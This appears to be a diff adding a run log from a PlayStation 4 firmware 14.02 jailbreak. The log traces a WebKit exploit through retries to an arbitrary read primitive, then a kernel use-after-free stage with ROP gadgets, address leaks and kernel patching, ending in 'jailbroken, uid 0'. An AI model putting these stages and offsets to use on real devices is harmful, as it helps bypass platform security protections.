@@ -1,0 +1,189 @@
+2026-11-17T15:29:33+00:00 [payload] TCP debug listener on 0.0.0.0:9023
+2026-11-17T15:29:33+00:00 [payload] UDP listener on 0.0.0.0:9023
+2026-11-17T15:29:33+00:00 [klog] UDP listener on 0.0.0.0:3232 -- payload printf
+2026-11-17T15:29:33+00:00 [run] server up on 192.168.1.75:8000
+2026-11-17T15:33:14+00:00 [run] page /
+2026-11-17T15:33:17+00:00 [run] page /launch.html
+2026-11-17T15:33:17+00:00 [page] launch.html alive ?v=sploithen124&log=1&afterglow=run&mode=goldhen&payload=goldhen.bin&attempts=15&g=drain:16&g=drainsz:0x4000
+2026-11-17T15:33:17+00:00 [ui] jb-g loaded ?v=sploithen124&log=1&afterglow=run&mode=goldhen&payload=goldhen.bin&attempts=15&g=drain:16&g=drainsz:0x4000
+2026-11-17T15:33:17+00:00 [st] BUILD jb=skipjb2 base=ef1670a
+2026-11-17T15:33:17+00:00 [st] FW 14.02
+2026-11-17T15:33:17+00:00 [st] PROOF-OK kernel-table-present  fw=14.02 missing=[] -- dump this firmware with kdump5.html and derive its table with tools/kderive.py; stage=pre_primitive
+2026-11-17T15:33:17+00:00 [st] PROOF-OK kpatch-table-present  missing=[] blob=patchset.bin (afterglow) -- build it from patches/<fw>.c, see patches/1300.c
+2026-11-17T15:33:17+00:00 [st] PROOF-OK payload-table-present  missing=[] payload=hen.bin|goldhen.bin (per ?mode)
+2026-11-17T15:33:17+00:00 [st] FW-STATUS state=14.02 webkit=assumed-13.52-identical kernel=afterglow-1402 (apm-UAF, offsets from 14.00 + shiftfit) payload=hen.bin|goldhen.bin
+2026-11-17T15:33:17+00:00 [st] FW-KTABLE idt_rsvd=undefined prison0=undefined rootvnode=undefined kpatch=patchset.bin (afterglow) payload=hen.bin|goldhen.bin (per ?mode) src=ps4_offsets.js
+2026-11-17T15:33:17+00:00 [wk] 1/15 ATTEMPT-START attempt-persisted=true-capture-ms=50-compose-ms=100
+2026-11-17T15:33:17+00:00 [st] WEBKIT-ATTEMPT 1/15
+2026-11-17T15:33:17+00:00 [wk] 1/15 SSV-BUILD k=2-n=16
+2026-11-17T15:33:17+00:00 [wk] 1/15 SSV-STORE-ENTER writer-ref=0xfffe
+2026-11-17T15:33:17+00:00 [wk] 1/15 SSV-BUILT duplicate-index=2
+2026-11-17T15:33:17+00:00 [wk] 1/15 SSV-STORED fake-host-and-probe-holder-not-serialized
+2026-11-17T15:33:17+00:00 [wk] 1/15 ADDROF-PREP-BEGIN slots=400000-bytes=3200000
+2026-11-17T15:33:17+00:00 [wk] 1/15 ADDROF-CARRIER-DONE host-holder-host-holder
+2026-11-17T15:33:17+00:00 [wk] 1/15 ADDROF-WRAPPER-READY wait=50ms
+2026-11-17T15:33:17+00:00 [wk] 1/15 ADDROF-POINTERS HOST=0x2026b5b80-TARGET=0x2026b5bc0-HOST2=0x2026b5b80-TARGET2=0x2026b5bc0
+2026-11-17T15:33:17+00:00 [wk] 1/15 ADDROF-COVERAGE chars=17701392-need=35402768-have=3200000-minSlots=4425346
+2026-11-17T15:33:17+00:00 [wk] 1/15 ADDROF-RETURNED sploithen-core-114
+2026-11-17T15:33:17+00:00 [wk] 1/15 ADDROF-COPY chars=17701392-source-covered=false
+2026-11-17T15:33:17+00:00 [wk] 1/15 ADDROF-FAIL repeat=true-distinct=true-plausible=true-covered=false-minSlots=4425346-retry-safe=true-candidate-seen=false-candidate-mutated=false
+2026-11-17T15:33:17+00:00 [wk] 1/15 TRAEGER-WACHSEN slots=4425346-bytes=35402768
+2026-11-17T15:33:17+00:00 [st] ADDROF-FAIL [1] repeat=true-distinct=true-plausible=true-covered=false-minSlots=4425346-retry-safe=true-candidate-seen=false-candidate-mutated=false
+2026-11-17T15:33:17+00:00 [wk] 1/15 CORE-RETRY reason=addrof-validation-next-attempt=2-limit=15
+2026-11-17T15:33:18+00:00 [wk] 2/15 ATTEMPT-START attempt-persisted=true-capture-ms=50-compose-ms=100
+2026-11-17T15:33:18+00:00 [st] WEBKIT-ATTEMPT 2/15
+2026-11-17T15:33:18+00:00 [wk] 2/15 SSV-BUILD k=2-n=16
+2026-11-17T15:33:18+00:00 [wk] 2/15 SSV-BUILT duplicate-index=2
+2026-11-17T15:33:18+00:00 [wk] 2/15 SSV-STORE-ENTER writer-ref=0xfffe
+2026-11-17T15:33:18+00:00 [wk] 2/15 SSV-STORED fake-host-and-probe-holder-not-serialized
+2026-11-17T15:33:18+00:00 [wk] 2/15 ADDROF-PREP-BEGIN slots=4425346-bytes=35402768
+2026-11-17T15:33:19+00:00 [wk] 2/15 ADDROF-CARRIER-DONE host-holder-host-holder
+2026-11-17T15:33:19+00:00 [wk] 2/15 ADDROF-WRAPPER-READY wait=50ms
+2026-11-17T15:33:19+00:00 [wk] 2/15 ADDROF-COVERAGE chars=34478608-need=68957200-have=35402768-minSlots=8619650
+2026-11-17T15:33:19+00:00 [wk] 2/15 ADDROF-RETURNED sploithen-core-114
+2026-11-17T15:33:19+00:00 [wk] 2/15 ADDROF-COPY chars=34478608-source-covered=false
+2026-11-17T15:33:19+00:00 [wk] 2/15 ADDROF-POINTERS HOST=0x201c54f80-TARGET=0x201c54fc0-HOST2=0x201c54f80-TARGET2=0x201c54fc0
+2026-11-17T15:33:19+00:00 [wk] 2/15 TRAEGER-WACHSEN slots=9000000-bytes=72000000
+2026-11-17T15:33:19+00:00 [wk] 2/15 ADDROF-FAIL repeat=true-distinct=true-plausible=true-covered=false-minSlots=8619650-retry-safe=true-candidate-seen=false-candidate-mutated=false
+2026-11-17T15:33:19+00:00 [st] ADDROF-FAIL [2] repeat=true-distinct=true-plausible=true-covered=false-minSlots=8619650-retry-safe=true-candidate-seen=false-candidate-mutated=false
+2026-11-17T15:33:19+00:00 [wk] 2/15 CORE-RETRY reason=addrof-validation-next-attempt=3-limit=15
+2026-11-17T15:33:20+00:00 [wk] 3/15 ATTEMPT-START attempt-persisted=true-capture-ms=50-compose-ms=100
+2026-11-17T15:33:20+00:00 [st] WEBKIT-ATTEMPT 3/15
+2026-11-17T15:33:20+00:00 [wk] 3/15 SSV-BUILD k=2-n=16
+2026-11-17T15:33:20+00:00 [wk] 3/15 SSV-BUILT duplicate-index=2
+2026-11-17T15:33:20+00:00 [wk] 3/15 SSV-STORE-ENTER writer-ref=0xfffe
+2026-11-17T15:33:20+00:00 [wk] 3/15 SSV-STORED fake-host-and-probe-holder-not-serialized
+2026-11-17T15:33:20+00:00 [wk] 3/15 ADDROF-PREP-BEGIN slots=9000000-bytes=72000000
+2026-11-17T15:33:21+00:00 [wk] 3/15 ADDROF-CARRIER-DONE host-holder-host-holder
+2026-11-17T15:33:21+00:00 [wk] 3/15 ADDROF-WRAPPER-READY wait=50ms
+2026-11-17T15:33:21+00:00 [wk] 3/15 ADDROF-COVERAGE chars=924176-need=1848336-have=72000000-minSlots=231042
+2026-11-17T15:33:21+00:00 [wk] 3/15 ADDROF-RETURNED sploithen-core-114
+2026-11-17T15:33:21+00:00 [wk] 3/15 ADDROF-COPY chars=924176-source-covered=true
+2026-11-17T15:33:21+00:00 [wk] 3/15 ADDROF-POINTERS HOST=0x201c54d80-TARGET=0x201c54dc0-HOST2=0x201c54d80-TARGET2=0x201c54dc0
+2026-11-17T15:33:21+00:00 [wk] 3/15 FAKE-ADDRESS host=0x201c54d80-fake=0x201c54d90-delta=0x10
+2026-11-17T15:33:21+00:00 [wk] 3/15 SSV-GROOM-ENTER n=16
+2026-11-17T15:33:21+00:00 [wk] 3/15 PREDECESSOR-FILLED qwords=65536-fake=0x201c54d90
+2026-11-17T15:33:21+00:00 [wk] 3/15 SSV-RETURNED-CLEARED length=327681-predecessor-cleared=true
+2026-11-17T15:33:21+00:00 [wk] 3/15 RW-CARRIER sid=0x10b10-vector=0x200bddd00-length=0x100-mode=0x0
+2026-11-17T15:33:21+00:00 [wk] 3/15 HOLDER cell=0x201c54dc0-textarea=0x20209b948-markerA=0x20241c160-markerB=0x20241c1a0
+2026-11-17T15:33:21+00:00 [wk] 3/15 RW-HEADER-HEX 100b010000280800a8411e020200000000ddbd0002000000000100000000000000000000000000005800000000000000
+2026-11-17T15:33:21+00:00 [wk] 3/15 JSC-PROFILE u8=0x28-u8flags=0x8-mode=0x0-obj=0x18-objflags=0x0-fn=0x1a-fnflags=0xe-nx=0x8-nxflags=0x0
+2026-11-17T15:33:21+00:00 [wk] 3/15 READ-PRIMITIVE-PASS arbitrary-read-established-firmware-offsets-asserted=none
+2026-11-17T15:33:22+00:00 [st] PAIR-STATUS state=disabled promoted=false   (promotion off: the 137 MB stays pinned)
+2026-11-17T15:33:22+00:00 [st] PRIMITIVE-OK
+2026-11-17T15:33:22+00:00 [st] BASES webkit=82f708000 libkernel=824ddc000
+2026-11-17T15:33:22+00:00 [st] HX1400-LIBKERNEL-ALIGN adjust=0x3d80 base=824ddc000
+2026-11-17T15:33:22+00:00 [st] PROOF-OK module-bases-0x4000-aligned
+2026-11-17T15:33:22+00:00 [st] PROOF-OK gadget-table-fits-module  15/15
+2026-11-17T15:33:22+00:00 [st] STUBS seeded=0 scanned=24
+2026-11-17T15:33:22+00:00 [st] PROOF-OK syscall-page-needs-stub
+2026-11-17T15:33:22+00:00 [st] AG-HANDOFF afterglow module pre-loaded, handing off
+2026-11-17T15:33:22+00:00 [st] AG [pre] params ?v=sploithen124&log=1&afterglow=run&mode=goldhen&payload=goldhen.bin&attempts=15&g=drain:16&g=drainsz:0x4000
+2026-11-17T15:33:22+00:00 [pre] params ?v=sploithen124&log=1&afterglow=run&mode=goldhen&payload=goldhen.bin&attempts=15&g=drain:16&g=drainsz:0x4000
+2026-11-17T15:33:22+00:00 [st] AG [pre] ua Mozilla/5.0 (PlayStation; PlayStation 4/14.02) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15
+2026-11-17T15:33:22+00:00 [pre] ua Mozilla/5.0 (PlayStation; PlayStation 4/14.02) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15
+2026-11-17T15:33:22+00:00 [st] AG afterglow -- supplied raw13 chain, rebuilt SploitHEN for PS4 14.02
+2026-11-17T15:33:22+00:00 afterglow -- supplied raw13 chain, rebuilt SploitHEN for PS4 14.02
+2026-11-17T15:33:22+00:00 [st] AG [SploitHEN] 14.02 startup options 0x20
+2026-11-17T15:33:22+00:00 [SploitHEN] 14.02 startup options 0x20
+2026-11-17T15:33:22+00:00 [st] AG [pre] 298776 bytes ready for PS4 14.02
+2026-11-17T15:33:22+00:00 [pre] 298776 bytes ready for PS4 14.02
+2026-11-17T15:33:22+00:00 [st] AG   pinned to core 6 of [6,7]
+2026-11-17T15:33:22+00:00   pinned to core 6 of [6,7]
+2026-11-17T15:33:22+00:00 [st] AG [1] firing first take ...
+2026-11-17T15:33:22+00:00 [1] firing first take ...
+2026-11-17T15:33:22+00:00 [st] AG     rop stack takes 70 calls per entry
+2026-11-17T15:33:22+00:00     rop stack takes 70 calls per entry
+2026-11-17T15:33:22+00:00 [st] AG     window 0.00 ms for 126 setsockopt in 2 entries
+2026-11-17T15:33:22+00:00     window 0.00 ms for 126 setsockopt in 2 entries
+2026-11-17T15:33:22+00:00 [st] AG [1] take returned -1, scanning 16384 bytes
+2026-11-17T15:33:22+00:00 [1] take returned -1, scanning 16384 bytes
+2026-11-17T15:33:22+00:00 [st] AG [1] leak: queue=-1 sprays=126 anchor=0xffffffff8a132c30 (both readings agree)
+2026-11-17T15:33:22+00:00 [1] leak: queue=-1 sprays=126 anchor=0xffffffff8a132c30 (both readings agree)
+2026-11-17T15:33:22+00:00 [st] AG     base 0xffffffff8a04c000
+2026-11-17T15:33:22+00:00     base 0xffffffff8a04c000
+2026-11-17T15:33:22+00:00 [st] AG     window 1.00 ms for 126 setsockopt in 2 entries
+2026-11-17T15:33:22+00:00     window 1.00 ms for 126 setsockopt in 2 entries
+2026-11-17T15:33:22+00:00 [st] AG [1b] gadget scan: chain=-1
+2026-11-17T15:33:22+00:00 [1b] gadget scan: chain=-1
+2026-11-17T15:33:22+00:00 [st] AG [1b] swap_rbp at scan+1808 rva=0xa81478 (shifted 1296)
+2026-11-17T15:33:22+00:00 [1b] swap_rbp at scan+1808 rva=0xa81478 (shifted 1296)
+2026-11-17T15:33:22+00:00 [st] AG [2] probe fd 104 on /dev/rng, 2256 bytes of spare room behind libc
+2026-11-17T15:33:22+00:00 [2] probe fd 104 on /dev/rng, 2256 bytes of spare room behind libc
+2026-11-17T15:33:22+00:00 [st] AG [3a] walking 64 of 420 entries, 141 mapped
+2026-11-17T15:33:22+00:00 [3a] walking 64 of 420 entries, 141 mapped
+2026-11-17T15:33:22+00:00 [st] AG     window 0.00 ms for 126 setsockopt in 2 entries
+2026-11-17T15:33:22+00:00     window 0.00 ms for 126 setsockopt in 2 entries
+2026-11-17T15:33:22+00:00 [st] AG [3] chain=-1 file=0xfffff02e06d28e38 ops=0xffffffff8bac84f8
+2026-11-17T15:33:22+00:00 [3] chain=-1 file=0xfffff02e06d28e38 ops=0xffffffff8bac84f8
+2026-11-17T15:33:22+00:00 [st] AG [4] mapping 62 at 0xfffff02d4c50b240 rights=0x5 ceiling=0x15
+2026-11-17T15:33:22+00:00 [4] mapping 62 at 0xfffff02d4c50b240 rights=0x5 ceiling=0x15
+2026-11-17T15:33:22+00:00 [st] AG     window 1.00 ms for 126 setsockopt in 2 entries
+2026-11-17T15:33:22+00:00     window 1.00 ms for 126 setsockopt in 2 entries
+2026-11-17T15:33:22+00:00 [st] AG [5] widen and hook: -1
+2026-11-17T15:33:22+00:00 [5] widen and hook: -1
+2026-11-17T15:33:22+00:00 [st] AG [5b] bootstrap fixup: offset byte at +113 shifted aa->ae (+0x400)
+2026-11-17T15:33:22+00:00 [5b] bootstrap fixup: offset byte at +113 shifted aa->ae (+0x400)
+2026-11-17T15:33:22+00:00 [st] AG [5b] bootstrap fixup: offset byte at +120 shifted aa->ae (+0x400)
+2026-11-17T15:33:22+00:00 [5b] bootstrap fixup: offset byte at +120 shifted aa->ae (+0x400)
+2026-11-17T15:33:22+00:00 [st] AG [6] kernel patched, rwx is open -- 4 shots used
+2026-11-17T15:33:22+00:00 [6] kernel patched, rwx is open -- 4 shots used
+2026-11-17T15:33:22+00:00 [st] AG [7] gate is live, thread 0xfffff02d4c1026f0
+2026-11-17T15:33:22+00:00 [7] gate is live, thread 0xfffff02d4c1026f0
+2026-11-17T15:33:22+00:00 [st] AG [7b] bcopy at 0xacd unresolved
+2026-11-17T15:33:22+00:00 [7b] bcopy at 0xacd unresolved
+2026-11-17T15:33:22+00:00 [st] AG [7b] bzero at 0x2bd79d unresolved
+2026-11-17T15:33:22+00:00 [7b] bzero at 0x2bd79d unresolved
+2026-11-17T15:33:23+00:00 [st] AG [7b] pagezero at 0x2bd7e1 unresolved
+2026-11-17T15:33:23+00:00 [7b] pagezero at 0x2bd7e1 unresolved
+2026-11-17T15:33:23+00:00 [st] AG [7b] memcpy at 0x2bd85d unresolved
+2026-11-17T15:33:23+00:00 [7b] memcpy at 0x2bd85d unresolved
+2026-11-17T15:33:23+00:00 [st] AG [7b] pagecopy at 0x2bd8a1 unresolved
+2026-11-17T15:33:23+00:00 [7b] pagecopy at 0x2bd8a1 unresolved
+2026-11-17T15:33:23+00:00 [st] AG [7b] copyin at 0x2bda4d unresolved
+2026-11-17T15:33:23+00:00 [7b] copyin at 0x2bda4d unresolved
+2026-11-17T15:33:23+00:00 [st] AG [7b] copyinstr at 0x2bdefd unresolved
+2026-11-17T15:33:23+00:00 [7b] copyinstr at 0x2bdefd unresolved
+2026-11-17T15:33:23+00:00 [st] AG [7b] copystr at 0x2bdfcd unresolved
+2026-11-17T15:33:23+00:00 [7b] copystr at 0x2bdfcd unresolved
+2026-11-17T15:33:23+00:00 [st] AG [7b] dlsym, first check at 0x1b7a43 unresolved
+2026-11-17T15:33:23+00:00 [7b] dlsym, first check at 0x1b7a43 unresolved
+2026-11-17T15:33:23+00:00 [st] AG [7b] dlsym, second check at 0x1b7a53 unresolved
+2026-11-17T15:33:23+00:00 [7b] dlsym, second check at 0x1b7a53 unresolved
+2026-11-17T15:33:23+00:00 [st] AG [7b] dlsym, nop and jump at 0x1b7a73 unresolved
+2026-11-17T15:33:23+00:00 [7b] dlsym, nop and jump at 0x1b7a73 unresolved
+2026-11-17T15:33:23+00:00 [st] AG [7b] load_prx at 0x1b7504 unresolved
+2026-11-17T15:33:23+00:00 [7b] load_prx at 0x1b7504 unresolved
+2026-11-17T15:33:23+00:00 [st] AG [7b] dlsym, open it to every caller at 0x1b7ab8 unresolved
+2026-11-17T15:33:23+00:00 [7b] dlsym, open it to every caller at 0x1b7ab8 unresolved
+2026-11-17T15:33:23+00:00 [st] AG [7b] self verification at 0x628684 unresolved
+2026-11-17T15:33:23+00:00 [7b] self verification at 0x628684 unresolved
+2026-11-17T15:33:23+00:00 [st] AG [7b] delayed panic on suspend shifted +768 -> 0x62926f
+2026-11-17T15:33:23+00:00 [7b] delayed panic on suspend shifted +768 -> 0x62926f
+2026-11-17T15:33:23+00:00 [st] AG [7b] adjusted 1 patch offsets for this firmware
+2026-11-17T15:33:23+00:00 [7b] adjusted 1 patch offsets for this firmware
+2026-11-17T15:33:23+00:00 [st] AG [8] patch table skipped by default -- gate and defuse still run
+2026-11-17T15:33:23+00:00 [8] patch table skipped by default -- gate and defuse still run
+2026-11-17T15:33:23+00:00 [st] AG [9] jailbroken, uid 0
+2026-11-17T15:33:23+00:00 [9] jailbroken, uid 0
+2026-11-17T15:33:23+00:00 [st] AG [10] kernel interface is live -- 220 handles held open
+2026-11-17T15:33:23+00:00 [10] kernel interface is live -- 220 handles held open
+2026-11-17T15:33:23+00:00 [st] AG [t] reading the padding at 0xffffffff8ab86400
+2026-11-17T15:33:23+00:00 [t] reading the padding at 0xffffffff8ab86400
+2026-11-17T15:33:23+00:00 [st] AG [t] it holds 0x0000000000000000
+2026-11-17T15:33:23+00:00 [t] it holds 0x0000000000000000
+2026-11-17T15:33:23+00:00 [st] AG [t] looking for the device table across 220 handles
+2026-11-17T15:33:23+00:00 [t] looking for the device table across 220 handles
+2026-11-17T15:33:23+00:00 [st] AG [t] 220 of 220 handles on the copy
+2026-11-17T15:33:23+00:00 [t] 220 of 220 handles on the copy
+2026-11-17T15:33:23+00:00 [st] AG [t] 4 of 4 queues on the copy
+2026-11-17T15:33:23+00:00 [t] 4 of 4 queues on the copy
+2026-11-17T15:33:23+00:00 [st] AG [t] note lists emptied on 4 of 4 queues
+2026-11-17T15:33:23+00:00 [t] note lists emptied on 4 of 4 queues
+2026-11-17T15:33:23+00:00 [st] AG [t] all 220 handles are on the copy
+2026-11-17T15:33:23+00:00 [t] all 220 handles are on the copy
+2026-11-17T15:33:23+00:00 [st] AG handles defused -- this page may close
+2026-11-17T15:33:23+00:00 [st] AG [p] payload skipped by default -- kernel stays patched, page holds
+2026-11-17T15:33:23+00:00 handles defused -- this page may close
+2026-11-17T15:33:23+00:00 [p] payload skipped by default -- kernel stays patched, page holds
+2026-11-17T15:39:18+00:00 [run] page /index.html
